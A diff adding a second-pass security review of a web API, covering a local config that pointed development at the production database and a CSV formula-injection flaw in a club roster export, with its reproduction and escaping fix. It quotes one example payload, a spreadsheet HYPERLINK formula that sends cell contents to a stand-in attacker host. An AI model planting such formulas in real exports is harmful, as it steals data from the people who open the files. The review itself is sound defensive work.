@@ -87,3 +87,78 @@ Fields like `displayName`, activity `notes`, and report `details` are stored exa
 6. When building the staff/admin web console (already on the `STATUS.md` roadmap), carry over the same output-escaping discipline used in `mail-templates.ts` and `links.controller.ts` for every free-text field it renders.
 
 **Not verified:** this review is static reading plus live testing of the Fantasy-edition dev server only; the Reality-edition deployment, the production Render environment, and the mobile client were not exercised.
+
+---
+
+## Second pass — 2026-11-29
+
+Re-ran the same style of review after ~20 commits (billing/RevenueCat subscriptions, creator payouts, R2 photo storage, a staff inbox, guild expansion, report/take-down, i18n). All three fixes from the first pass were confirmed still in place by reading the current code before re-testing anything.
+
+### Before anything else: local `.env` was pointed at the live Render database
+
+`apps/api/.env` had **two `DATABASE_URL` lines**. The first (commented, documented) pointed at the local Docker Postgres; a second line appended lower in the file — with the real Resend API key and `PUBLIC_API_URL=https://ascensis-api.onrender.com` right after it — silently overrode it, because dotenv keeps the *last* occurrence of a repeated key. **Local `pnpm api:dev` was therefore talking to the live Render Postgres and would have sent real mail through the production Resend key**, not the local test database the `docker-compose:` comment above it describes. This is almost certainly leftover from testing a production deploy and forgetting to revert the local file.
+
+- Checked first, before anything else: `.env` is correctly gitignored (`.env`, `.env.*`) and has never been committed — `git log --all --full-history -- apps/api/.env` returns nothing. This did **not** leak through the repo; it was a local-machine-only exposure.
+- A read-only `prisma migrate status` was the only command run against that connection before this was caught; it failed to connect ("Server has closed the connection") and changed nothing.
+- **Fixed, with your go-ahead:** the stray `DATABASE_URL` override, the live `RESEND_API_KEY`, and the production `PUBLIC_API_URL` are now commented out in `apps/api/.env` (not deleted, so they're there for reference) with a note explaining why. Local dev now resolves to `localhost:5544` again, and no real emails can be sent locally until a key is deliberately put back.
+- **Recommendation:** this class of mistake (a second, lower, undocumented key silently winning) is easy to reintroduce. Consider either a startup check that warns on duplicate keys in `.env`, or just a habit of `grep -c '^DATABASE_URL=' apps/api/.env` before trusting what a session is connected to.
+
+### Findings this pass
+
+| # | Finding | Severity | Status |
+|---|---|---|---|
+| 7 | Local `.env` silently pointed dev at the production database + a live email key (see above) | High (operational) | Fixed |
+| 8 | **CSV/formula injection in `GET /organisations/:id/roster.csv`** | Medium | Fixed |
+| 9 | Paid features are not yet enforced server-side (`enforced: false`) | Informational | By design, confirm before charging |
+
+#### 8. CSV/formula injection in the club roster export (Medium)
+
+`OrgsController.roster()` (`modules/orgs/orgs.controller.ts:235`) builds a CSV of each member's `user_id, display_name, role, joined_at` and sends it with `Content-Type: text/csv`. The `csv()` helper only doubles embedded quotes — it does nothing about a value that *starts* with `=`, `+`, `-`, `@`, or a tab, which Excel, Google Sheets, Numbers, and LibreOffice Calc all treat as the start of a formula when the file is opened. `display_name` is free text a member fully controls (`z.string().trim().min(2).max(40)`, no character restriction).
+
+**Reproduced live, end to end, with throwaway accounts:**
+1. Created a test creator code and gave a test account ("A") the free club that comes with it (the normal creator-club flow).
+2. Set a second test account's ("B") display name to `=1+1` via `PATCH /me/profile` — accepted with no complaint.
+3. B joined A's club with the creator code (`POST /organisations/join`) — a completely ordinary, self-service action any member can take.
+4. A, as the club's organiser, exported the roster (`GET /organisations/:id/roster.csv`). The raw response:
+   ```
+   user_id,display_name,role,joined_at
+   "4ecd7628-...","Audit2A","organiser","2026-11-29T01:27:41.879Z"
+   "63b9df11-...","=1+1","member","2026-11-29T01:27:41.981Z"
+   ```
+   That cell is a live formula the moment the file is opened in a spreadsheet, not an escaped string.
+
+A real attacker's payload wouldn't be `=1+1` — it would be something like `=HYPERLINK("https://attacker.example/c?v="&A1,"Open")` (exfiltrates other cells in the sheet to an attacker URL when clicked, or auto-opens in older Excel/Sheets configurations) or, on an unpatched/legacy Excel install with DDE still enabled, a command-execution payload. The victim is whoever runs a club and exports its roster — i.e. exactly the kind of non-technical "creator"/organiser this feature is for. This needs **no special access**: any member who can join a club (self-service, no approval) can poison the export every organiser of that club will eventually run.
+
+**Fix:** before quoting, prefix any value whose first character is `=`, `+`, `-`, `@`, tab, or CR with a single quote `'` (the standard mitigation — spreadsheet apps then show it as literal text, not a formula). Apply it in the shared `csv()` helper in `orgs.controller.ts` so every column is covered, and audit for any other CSV/XLSX export before it ships (none other than this one exists today — `imports.controller.ts`'s `csv` field is an *input*, parsed as data, never re-exported or opened server-side, so it's not subject to this).
+```js
+const UNSAFE_LEADING = /^[=+\-@\t\r]/;
+const csv = (value: unknown) => {
+  const s = String(value ?? '');
+  return `"${(UNSAFE_LEADING.test(s) ? `'${s}` : s).replaceAll('"', '""')}"`;
+};
+```
+
+**Fixed.** Applied exactly the snippet above to `orgs.controller.ts`'s `csv()` helper, then re-ran the same reproduction with fresh throwaway accounts against the running local server: `B`'s `=1+1` display name now comes back in the export as `"'=1+1"` — the leading apostrophe makes every spreadsheet app treat it as literal text rather than a formula. Test accounts and the throwaway creator/club rows were deleted afterward (`DELETE /me` for the accounts, direct cleanup for the `Influencer`/`Organisation` rows); zero rows remain.
+
+#### 9. Paid features not yet enforced (Informational)
+`GET /me/entitlements` returned `"enforced": false` for both `coach` and `organisations` during testing, and `requires-feature.ts`'s `@RequiresFeature()` guard presumably respects that same flag (matches the `STATUS.md`/commit history note "Plans coming soon while billing is off"). This is clearly deliberate for the current soft-launch state, not a bug — flagging only so it's on record: before the paywall is actually turned on, re-test that `@RequiresFeature('organisations')` on `POST /organisations` (and any other gated route) truly blocks a user with no entitlement once `enforced` flips to `true`.
+
+### What else was tested and held up this pass
+
+- **RevenueCat webhook (`POST /billing/revenuecat/webhook`)** — forged events with no `Authorization` header and with a garbage one were both rejected `401` before any entitlement sync ran. The comparison uses `timingSafeEqual` with a length check first (correct pattern — `timingSafeEqual` throws on mismatched lengths rather than returning false).
+- **Billing/admin endpoints** (`/admin/subscriptions`, `/admin/entitlements/comp`, `DELETE /admin/entitlements/comp/:userId/:feature`) — all `403` for a verified non-admin account; worked correctly for an admin test account (promoted via direct DB write for testing, since no email provider is configured locally).
+- **New email-verification gate** (`EMAIL_NOT_VERIFIED`, `common/auth.ts`) — fails closed by default: every route needs `@AllowUnverified()` explicitly or it 403s an unverified account, including ones I expected to slip through. This blocked most of my initial test battery until I verified the test accounts directly in the DB, which is itself a good sign.
+- **Staff inbox** (`/staff/counts`, `/staff/reports`, `/staff/reports/:id/decision`, `/staff/reports/:id/remove-photo`) — `403` for a non-admin account throughout; a user can't resolve or dismiss their own filed report (also `403`, preventing a reporter from "reviewing" themselves).
+- **Referral/creator codes** — one code per account enforced (`409` on a second attach attempt), creator management (`/admin/creators*`) is admin-only, the public report page (`/creators/report/:token`) only resolves a hashed token, not the influencer id, and returns the same 404 shape for a garbage token as for a real-but-wrong one (no distinguishing signal). The `/c/:code` club-share page HTML-escapes the code even when it's an XSS-shaped string (tested a `<script>` payload as the code param; came back as a clean 404, nothing reflected).
+- **Guild role/permission logic** (`guilds.controller.ts`) — an officer cannot kick another officer or the leader (`target.role === 'leader' || (actor.role === 'officer' && target.role !== 'member')` guard), and transferring leadership atomically demotes the outgoing leader to officer in the same transaction rather than leaving two leaders or a gap.
+- **R2 photo storage abstraction** (`common/photo-storage.ts`) — not reachable from this pass (no R2 credentials configured locally, so photos still store in Postgres as designed), but the code read cleanly: keys are namespaced by owner id/guild id/org id, signed URLs are short-lived, and `discardPrefix` is used on account/guild deletion to avoid orphaned objects. Worth a follow-up live check once R2 credentials exist in a test environment.
+- **Regression checks** (JWT `alg:none` forgery, mass-assignment of `role`, SQLi-style payloads, CORS origin reflection in dev, login rate limiting) — all still behave exactly as in the first pass.
+
+### Suggested next steps, in priority order (this pass)
+
+1. ~~Fix the CSV injection in `roster.csv` (finding 8)~~ — done, see above. **Deploy this to the API (push/deploy as usual) — it's a server-only change, no mobile build or EAS/TestFlight needed.**
+2. Double-check no other local `.env` (or `.env.*`) file on this machine has a similar trailing override before the next session that runs `pnpm api:dev` or any seed/test script.
+3. Before turning on billing enforcement, explicitly re-test that `@RequiresFeature()` blocks the gated actions (finding 9).
+4. Carry the same CSV-injection check forward to any future export (the organiser belt/roster screens, a staff export, anything that writes a spreadsheet file from user-controlled text).
+
+**Not verified this pass:** R2-backed photo storage (no credentials locally), the Reality edition, the production Render deployment, and the mobile client.
